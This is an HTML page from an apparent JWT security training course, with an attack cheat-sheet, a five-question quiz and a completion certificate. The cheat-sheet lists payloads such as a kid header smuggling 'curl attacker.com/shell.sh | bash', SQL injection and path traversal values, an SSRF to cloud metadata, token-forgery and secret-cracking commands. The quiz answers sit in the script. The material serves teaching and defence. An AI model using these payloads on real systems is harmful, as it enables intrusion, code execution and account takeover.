@@ -1,0 +1,341 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>JWT Security Mastery — Summary & Certificate</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Space+Grotesk:wght@400;500;700&display=swap');
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0a0e17;--bg2:#111827;--bg3:#1a2236;--surface:#1e293b;--border:#2d3a52;--text:#e2e8f0;--text2:#94a3b8;--text3:#64748b;--accent:#00e5a0;--accent2:#00c9ff;--red:#ff4d6a;--orange:#ff9f43;--yellow:#ffd93d;--purple:#a78bfa;--mono:'JetBrains Mono',monospace;--sans:'Space Grotesk',sans-serif}
+body{background:var(--bg);color:var(--text);font-family:var(--sans);line-height:1.6;min-height:100vh;overflow-x:hidden}
+.progress-wrap{position:fixed;top:0;left:0;width:100%;height:3px;background:var(--bg2);z-index:1000}
+.progress-bar{height:100%;background:linear-gradient(90deg,var(--accent),var(--accent2));width:100%}
+.topnav{position:fixed;top:3px;left:0;width:100%;background:rgba(10,14,23,.92);backdrop-filter:blur(12px);border-bottom:1px solid var(--border);z-index:999;display:flex;align-items:center;justify-content:space-between;padding:.6rem 1.5rem;font-family:var(--mono);font-size:.82rem}
+.topnav a{color:var(--accent);text-decoration:none}.topnav a:hover{color:var(--accent2)}
+.topnav .page-ind{color:var(--text2)}
+.topnav .disabled{color:var(--text3);pointer-events:none}
+.hamburger{background:none;border:none;color:var(--text);font-size:1.2rem;cursor:pointer;padding:4px 8px}
+.sidebar{position:fixed;top:52px;left:0;width:230px;height:calc(100vh - 52px);background:var(--bg2);border-right:1px solid var(--border);padding:1.2rem .8rem;overflow-y:auto;z-index:998;transform:translateX(-100%);transition:transform .3s}
+.sidebar.open{transform:translateX(0)}
+.sidebar a{display:block;color:var(--text2);text-decoration:none;font-size:.78rem;padding:.45rem .6rem;border-radius:6px;margin-bottom:2px;transition:all .2s;font-family:var(--mono)}
+.sidebar a:hover,.sidebar a.active{background:var(--bg3);color:var(--accent)}
+.sidebar a.active{border-left:2px solid var(--accent)}
+.main{margin-top:52px;padding:2.5rem 2rem;max-width:960px;margin-left:auto;margin-right:auto}
+@media(min-width:1100px){.sidebar{transform:translateX(0)}.main{margin-left:230px;max-width:820px}}
+.section-title{font-size:1.3rem;font-weight:700;margin:2.5rem 0 1rem;position:relative;padding-left:1rem}
+.section-title::before{content:'';position:absolute;left:0;top:4px;bottom:4px;width:3px;background:var(--accent);border-radius:2px}
+.page-header{font-size:1.8rem;font-weight:700;margin-bottom:.4rem}
+.page-sub{color:var(--text2);font-size:.92rem;margin-bottom:2rem}
+code{font-family:var(--mono);background:var(--bg3);padding:2px 6px;border-radius:4px;font-size:.82rem;color:var(--accent)}
+
+/* Collapsible cheatsheet */
+.cheat-section{margin-bottom:.6rem}
+.cheat-header{background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:.8rem 1.2rem;cursor:pointer;display:flex;justify-content:space-between;align-items:center;font-size:.88rem;font-weight:600;transition:all .2s}
+.cheat-header:hover{border-color:var(--accent)}
+.cheat-chevron{color:var(--text3);transition:transform .3s;font-size:.9rem}
+.cheat-section.open .cheat-chevron{transform:rotate(180deg)}
+.cheat-body{max-height:0;overflow:hidden;transition:max-height .4s ease}
+.cheat-section.open .cheat-body{max-height:2000px}
+.cheat-content{padding:1rem 1.2rem;background:var(--bg2);border:1px solid var(--border);border-top:none;border-radius:0 0 8px 8px;font-family:var(--mono);font-size:.75rem;color:var(--text2);line-height:1.8;white-space:pre-wrap}
+
+/* Final quiz */
+.final-quiz{background:var(--surface);border:1px solid var(--border);border-radius:12px;padding:1.5rem;margin:1.5rem 0}
+.fq-question{margin-bottom:1.5rem}
+.fq-text{font-size:.88rem;margin-bottom:.6rem}
+.fq-options{display:flex;flex-direction:column;gap:.4rem}
+.fq-opt{background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:.5rem .8rem;cursor:pointer;font-size:.78rem;font-family:var(--mono);transition:all .2s}
+.fq-opt:hover{border-color:var(--accent)}
+.fq-opt.correct{border-color:var(--accent);background:rgba(0,229,160,.1);color:var(--accent)}
+.fq-opt.wrong{border-color:var(--red);background:rgba(255,77,106,.1);color:var(--red)}
+.fq-opt.disabled{pointer-events:none;opacity:.5}
+.btn{padding:.5rem 1.2rem;border-radius:6px;border:none;cursor:pointer;font-family:var(--mono);font-size:.78rem;font-weight:600;transition:all .2s}
+.btn-primary{background:var(--accent);color:var(--bg)}.btn-primary:hover{background:var(--accent2)}
+
+/* Certificate */
+.cert-wrap{display:none;text-align:center;margin:2rem 0}
+.cert-wrap.show{display:block}
+.cert{background:linear-gradient(135deg,var(--bg2),var(--bg3));border:2px solid var(--accent);border-radius:16px;padding:3rem 2rem;position:relative;overflow:hidden;max-width:600px;margin:0 auto}
+.cert::before{content:'';position:absolute;top:-50%;left:-50%;width:200%;height:200%;background:conic-gradient(from 0deg,transparent,rgba(0,229,160,.05),transparent,rgba(0,201,255,.05),transparent);animation:certSpin 8s linear infinite}
+@keyframes certSpin{to{transform:rotate(360deg)}}
+.cert-inner{position:relative;z-index:1}
+.cert-badge{font-size:3rem;margin-bottom:.5rem}
+.cert h2{font-size:1.4rem;color:var(--accent);margin-bottom:.2rem}
+.cert .cert-name{font-size:1.1rem;color:var(--text);margin-bottom:1rem}
+.cert .cert-detail{font-size:.78rem;color:var(--text2);font-family:var(--mono)}
+.cert .cert-date{font-size:.72rem;color:var(--text3);margin-top:1rem;font-family:var(--mono)}
+
+/* Checklist */
+.wild-list{list-style:none;padding:0;margin:1rem 0}
+.wild-list li{font-size:.85rem;color:var(--text2);padding:.5rem 0 .5rem 1.6rem;position:relative;border-bottom:1px solid var(--border)}
+.wild-list li::before{content:'▹';position:absolute;left:0;color:var(--accent);font-weight:700}
+
+/* Confetti canvas */
+#confetti{position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:3000}
+
+.nav-bottom{display:flex;justify-content:space-between;margin-top:3rem;padding-top:1.5rem;border-top:1px solid var(--border)}
+.nav-bottom a{color:var(--accent);text-decoration:none;font-family:var(--mono);font-size:.85rem}
+</style>
+</head>
+<body>
+<div class="progress-wrap"><div class="progress-bar"></div></div>
+<canvas id="confetti"></canvas>
+<nav class="topnav">
+  <button class="hamburger" onclick="document.querySelector('.sidebar').classList.toggle('open')">&#9776;</button>
+  <a href="page7.html">&larr; Prev</a>
+  <span class="page-ind">8 / 8</span>
+  <span class="disabled">Next &rarr;</span>
+</nav>
+<aside class="sidebar">
+  <a href="index.html">1. Welcome &amp; Big Picture</a>
+  <a href="page2.html">2. Core Concepts A</a>
+  <a href="page3.html">3. Core Concepts B</a>
+  <a href="page4.html">4. Request/Response Lab</a>
+  <a href="page5.html">5. Advanced Edge Cases</a>
+  <a href="page6.html">6. CVE Deep-Dives</a>
+  <a href="page7.html">7. Mastery MCQ Challenge</a>
+  <a href="page8.html" class="active">8. Summary &amp; Cert</a>
+</aside>
+<main class="main">
+  <h1 class="page-header">Summary &amp; Completion</h1>
+  <p class="page-sub">Review your knowledge with the cheat-sheet, take the final intuition check, and earn your certificate.</p>
+
+  <h2 class="section-title">Key Takeaways Cheat-Sheet</h2>
+  <p style="color:var(--text2);font-size:.85rem;margin-bottom:1rem">Click each section to expand. Bookmark this page as a quick reference.</p>
+
+  <div class="cheat-section" onclick="this.classList.toggle('open')">
+    <div class="cheat-header">Foundational Attacks (Quick Wins)<span class="cheat-chevron">▼</span></div>
+    <div class="cheat-body"><div class="cheat-content">1. "none" Algorithm  → Set alg:"none", remove signature, keep trailing dot
+   Variations: None, NONE, nOnE (bypass case checks)
+
+2. Missing Sig Verify → Modify payload, keep old signature
+   Root cause: jwt.decode(verify=False) or manual base64 decode
+
+3. Weak Secret        → Hashcat -m 16500 with rockyou.txt
+   Min: 256 bits random for HS256. "secret" ≈ 27 bits = instant crack
+
+4. Algo Confusion     → Change RS256→HS256, sign with public key
+   Public key from: /.well-known/jwks.json
+   Fix: Explicitly whitelist algorithms, never trust token header</div></div>
+  </div>
+
+  <div class="cheat-section" onclick="this.classList.toggle('open')">
+    <div class="cheat-header">Header Injection Attacks<span class="cheat-chevron">▼</span></div>
+    <div class="cheat-body"><div class="cheat-content">kid (Key ID):
+  SQLi  → {"kid": "' UNION SELECT 'secret'--"}
+  Path  → {"kid": "../../../../dev/null"}  → sign with ""
+  Cmd   → {"kid": "x; curl attacker.com/shell.sh | bash #"}
+
+jku (JWK Set URL):
+  → Point to attacker.com/malicious-jwks.json
+  → SSRF: http://169.254.169.254/latest/meta-data/
+  → DNS rebinding through attacker domain
+
+jwk (Embedded Key):
+  → Embed YOUR public key in the token header
+  → Sign with YOUR private key → self-signed auth bypass
+  → CVE-2018-0114 (PyJWT), CVE-2025-24976 (Docker Registry)</div></div>
+  </div>
+
+  <div class="cheat-section" onclick="this.classList.toggle('open')">
+    <div class="cheat-header">Claims &amp; Lifecycle Attacks<span class="cheat-chevron">▼</span></div>
+    <div class="cheat-body"><div class="cheat-content">Privilege Escalation:
+  role: "user" → "admin" | is_admin: false → true
+  permissions: ["read"] → ["read","write","admin"]
+  subscription: "free" → "enterprise"
+  tenant_id: "company_A" → "company_B"  (cross-tenant!)
+
+Timing:
+  exp: set to 9999999999 or remove entirely
+  Clock skew: nbf +10 min might work within 15-min tolerance
+
+Issuer Array (CVE-2025-30144):
+  "iss": ["attacker.com", "valid.com"]
+  Validation passes, downstream uses first element
+
+Revocation Bypass:
+  Remove jti → can't be added to revocation list
+  Predictable jti → collision attack
+  Missing nonce → unlimited replay (CVE-2023-35348)
+
+Race Conditions:
+  50 simultaneous refresh requests → multiple valid sessions
+  Fix: Cookie expiration skew (30s before server expiry)</div></div>
+  </div>
+
+  <div class="cheat-section" onclick="this.classList.toggle('open')">
+    <div class="cheat-header">2025 CVE Quick Reference<span class="cheat-chevron">▼</span></div>
+    <div class="cheat-body"><div class="cheat-content">CVE-2025-30144 | fast-jwt     | Issuer array bypass → SSO hijacking
+CVE-2025-24976 | Docker Dist   | JWK verification bypass → supply chain
+CVE-2025-27144 | go-jose       | Memory DoS via excessive periods
+CVE-2025-7079  | bluebell-plus | Hard-coded secret "bluebell-plus"
+CVE-2025-4692  | ABUP Cloud    | Privilege escalation in IoT platform
+CVE-2025-6950  | Moxa devices  | Hard-coded secret in firmware
+CVE-2024-48916 | Ceph RadosGW  | alg=none bypass in OIDC
+CVE-2023-35348 | MS AD FS      | Token replay via missing nonce</div></div>
+  </div>
+
+  <div class="cheat-section" onclick="this.classList.toggle('open')">
+    <div class="cheat-header">Tool Arsenal<span class="cheat-chevron">▼</span></div>
+    <div class="cheat-body"><div class="cheat-content">jwt_tool   → Swiss army knife: jwt_tool.py TOKEN -M all
+Hashcat    → Crack secrets: hashcat -a 0 -m 16500 token.txt wordlist
+John       → Alt cracker: jwt2john.py → john --wordlist
+Burp Suite → JWT Editor extension for visual tampering
+jwt.io     → Quick decode and inspection
+JWTAuditor → 2025 browser-based, 15+ vuln types
+
+Quick commands:
+  jwt_tool.py TOKEN -X n          # None algorithm
+  jwt_tool.py TOKEN -X k          # Algo confusion
+  jwt_tool.py TOKEN -C -d dict    # Crack secret
+  jwt_tool.py TOKEN -X i          # JWK injection
+  jwt_tool.py TOKEN -I -pc role -pv admin  # Tamper claim</div></div>
+  </div>
+
+  <h2 class="section-title">Final Intuition Check</h2>
+  <p style="color:var(--text2);font-size:.85rem;margin-bottom:1rem">5 rapid-fire questions. Score 5/5 to unlock the certificate.</p>
+
+  <div class="final-quiz" id="finalQuiz">
+    <div id="fqContainer"></div>
+    <div style="text-align:center;margin-top:1.5rem">
+      <button class="btn btn-primary" onclick="submitFinal()" id="submitBtn">Submit Answers</button>
+      <div id="fqResult" style="margin-top:1rem;font-family:var(--mono);font-size:.9rem"></div>
+    </div>
+  </div>
+
+  <div class="cert-wrap" id="certWrap">
+    <div class="cert">
+      <div class="cert-inner">
+        <div class="cert-badge">🔐</div>
+        <h2>JWT Security Mastery</h2>
+        <div class="cert-name">Course Completed</div>
+        <div class="cert-detail">Demonstrated proficiency in JWT architecture, exploitation techniques, CVE analysis, and secure implementation patterns.</div>
+        <div class="cert-detail" style="margin-top:.6rem">12+ attack techniques &bull; 8 real CVEs &bull; 5/5 final quiz</div>
+        <div class="cert-date" id="certDate"></div>
+      </div>
+    </div>
+  </div>
+
+  <h2 class="section-title">Test Yourself in the Wild</h2>
+  <ul class="wild-list">
+    <li>Set up PortSwigger Web Security Academy JWT labs and complete all challenges</li>
+    <li>Deploy WebGoat or DVWA locally and run a full JWT pentest</li>
+    <li>Practice with jwt_tool on intentionally vulnerable tokens</li>
+    <li>Try Hashcat mode 16500 on sample tokens with known weak secrets</li>
+    <li>Read the actual RFCs: RFC 7519 (JWT), RFC 7517 (JWK), RFC 7516 (JWE)</li>
+    <li>Set up a Burp Suite JWT extension and intercept real application traffic</li>
+    <li>Review open-source projects for hard-coded JWT secrets (use grep patterns from Module 5)</li>
+    <li>Follow CVE databases for new JWT-related vulnerabilities monthly</li>
+  </ul>
+
+  <div class="nav-bottom">
+    <a href="page7.html">&larr; MCQ Challenge</a>
+    <a href="index.html">Back to Start ↺</a>
+  </div>
+</main>
+
+<script>
+const finalQs=[
+  {q:'A server normally uses RS256. You change the token to HS256 and sign with the public key. The server accepts it. What\'s the one-line fix?',
+   opts:['Rotate the RSA keys more frequently','Specify algorithms: ["RS256"] in the verify function (never trust the token header)','Block HS256 at the firewall level','Increase the RSA key size to 4096 bits'],correct:1},
+  {q:'You find a JWT with no exp claim. The server accepts it. What TWO things does this confirm?',
+   opts:['The token uses JWE encryption and expiration is handled differently','The server doesn\'t enforce token expiration AND the token can live forever','The server has a 24-hour default expiration built in','The clock on the server is misconfigured'],correct:1},
+  {q:'What makes CVE-2025-24976 a supply chain attack vector?',
+   opts:['It targets npm package dependencies','Forged tokens allow pushing malicious container images to Docker registries','It modifies JWT libraries during compilation','It injects code into CI/CD pipeline secrets'],correct:1},
+  {q:'A token has jti:"token_1714567890000". Why is this dangerous?',
+   opts:['The jti is too long for database storage','The jti is timestamp-based and predictable — enables collision attacks','The jti format violates RFC 7519 requirements','Numeric jti values overflow 32-bit integers'],correct:1},
+  {q:'You log out of an app but your old JWT still works for 15 more minutes. What infrastructure is the app missing?',
+   opts:['A CDN that invalidates cached tokens','A token revocation mechanism (e.g., Redis-backed jti blacklist)','HTTPS which would prevent token interception','A longer refresh token rotation interval'],correct:1}
+];
+
+let fqAnswers=new Array(finalQs.length).fill(-1);
+
+function renderFinal(){
+  const c=document.getElementById('fqContainer');
+  c.innerHTML='';
+  finalQs.forEach((q,qi)=>{
+    const div=document.createElement('div');
+    div.className='fq-question';
+    div.innerHTML=`<div class="fq-text"><strong>Q${qi+1}.</strong> ${q.q}</div>
+      <div class="fq-options">${q.opts.map((o,oi)=>`<div class="fq-opt" data-qi="${qi}" data-oi="${oi}" onclick="selectFQ(${qi},${oi},this)">${String.fromCharCode(65+oi)}) ${o}</div>`).join('')}</div>`;
+    c.appendChild(div);
+  });
+}
+
+function selectFQ(qi,oi,el){
+  if(el.classList.contains('disabled'))return;
+  document.querySelectorAll(`.fq-opt[data-qi="${qi}"]`).forEach(o=>o.classList.remove('correct'));
+  el.classList.add('correct');
+  fqAnswers[qi]=oi;
+}
+
+function submitFinal(){
+  if(fqAnswers.includes(-1)){document.getElementById('fqResult').innerHTML='<span style="color:var(--orange)">Please answer all 5 questions first.</span>';return}
+  let fScore=0;
+  finalQs.forEach((q,qi)=>{
+    const opts=document.querySelectorAll(`.fq-opt[data-qi="${qi}"]`);
+    opts.forEach((o,oi)=>{
+      o.classList.remove('correct','wrong');
+      o.classList.add('disabled');
+      if(oi===q.correct)o.classList.add('correct');
+      else if(oi===fqAnswers[qi])o.classList.add('wrong');
+    });
+    if(fqAnswers[qi]===q.correct)fScore++;
+  });
+  document.getElementById('submitBtn').style.display='none';
+  const r=document.getElementById('fqResult');
+  if(fScore===5){
+    r.innerHTML=`<span style="color:var(--accent);font-size:1.1rem">🎉 Perfect score! ${fScore}/5 — Certificate unlocked!</span>`;
+    document.getElementById('certWrap').classList.add('show');
+    document.getElementById('certDate').textContent='Completed: '+new Date().toLocaleDateString('en-US',{year:'numeric',month:'long',day:'numeric'});
+    launchConfetti();
+  }else{
+    r.innerHTML=`<span style="color:var(--orange)">${fScore}/5 — You need 5/5 to unlock the certificate. <button class="btn btn-primary" onclick="resetFinal()" style="margin-left:.5rem">Try Again</button></span>`;
+  }
+}
+
+function resetFinal(){
+  fqAnswers=new Array(finalQs.length).fill(-1);
+  document.getElementById('submitBtn').style.display='inline-block';
+  document.getElementById('fqResult').innerHTML='';
+  renderFinal();
+}
+
+// Confetti
+function launchConfetti(){
+  const canvas=document.getElementById('confetti');
+  const ctx=canvas.getContext('2d');
+  canvas.width=window.innerWidth;canvas.height=window.innerHeight;
+  const colors=['#00e5a0','#00c9ff','#ff4d6a','#ff9f43','#ffd93d','#a78bfa'];
+  const particles=[];
+  for(let i=0;i<150;i++){
+    particles.push({
+      x:Math.random()*canvas.width,y:Math.random()*canvas.height-canvas.height,
+      w:Math.random()*8+4,h:Math.random()*6+2,
+      color:colors[Math.floor(Math.random()*colors.length)],
+      vx:(Math.random()-.5)*3,vy:Math.random()*4+2,
+      rot:Math.random()*360,rotV:(Math.random()-.5)*10,
+      life:1
+    });
+  }
+  function animate(){
+    ctx.clearRect(0,0,canvas.width,canvas.height);
+    let alive=false;
+    particles.forEach(p=>{
+      if(p.life<=0)return;
+      alive=true;
+      p.x+=p.vx;p.y+=p.vy;p.rot+=p.rotV;p.vy+=.05;p.life-=.003;
+      ctx.save();ctx.translate(p.x,p.y);ctx.rotate(p.rot*Math.PI/180);
+      ctx.globalAlpha=p.life;ctx.fillStyle=p.color;
+      ctx.fillRect(-p.w/2,-p.h/2,p.w,p.h);ctx.restore();
+    });
+    if(alive)requestAnimationFrame(animate);
+    else{ctx.clearRect(0,0,canvas.width,canvas.height)}
+  }
+  animate();
+}
+
+renderFinal();
+</script>
+</body>
+</html>
